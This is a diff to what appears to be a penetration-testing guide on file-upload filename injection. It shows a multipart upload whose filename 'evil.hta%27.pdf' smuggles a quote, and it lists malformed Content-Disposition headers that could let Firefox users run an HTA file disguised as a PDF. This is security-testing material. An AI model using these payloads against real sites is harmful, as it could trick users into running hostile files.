@@ -72,3 +72,13 @@ Content-Type: text/html
 Content-Disposition: form-data; name=uploadFile; filename=evil.hta%27.pdf
 Content-Type: text/html
 ```
+
+## What To look for on the response (Either in burp or firefox)
+You need to be looking out for the Content-Disposition Response Header
+Here are a few that would indicate a Firefox user would be able to possibly run your file.
+
+```bash
+Content-Disposition: attachment; filename="evil.hta".pdf"
+Content-Disposition: attachment; filename=evil.hta .pdf
+Content-Disposition: attachment; filename='evil.hta'.pdf'
+```
